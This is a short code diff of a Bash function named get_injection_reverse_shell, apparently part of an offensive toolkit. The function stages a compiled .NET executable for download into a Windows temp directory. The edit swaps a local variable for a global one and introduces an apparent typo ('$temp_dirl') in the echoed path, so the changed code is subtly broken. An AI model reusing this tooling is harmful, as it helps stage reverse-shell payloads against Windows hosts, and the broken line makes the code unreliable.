@@ -84,11 +84,11 @@ get_injection_reverse_shell() {
     if [[ -f $target_zip_file ]]; then
         unzip -o $target_zip_file
     fi
-    local temp_dir_local="$(get_windows_temp_dir)"
+    set_windows_temp_dir
     if [[ -f $target_build_dir/$dotnet_project_name.exe ]]; then
-        generate_windows_download "$target_build_dir\\$dotnet_project_name.exe" "$temp_dir_local\\$dotnet_project_name.exe"
+        generate_windows_download "$target_build_dir\\$dotnet_project_name.exe" "$temp_dir\\$dotnet_project_name.exe"
     fi
-    echo "$temp_dir_local\\$dotnet_project_name.exe"
+    echo "$temp_dirl\\$dotnet_project_name.exe"
 }
 
 # you need to have elevated privileges
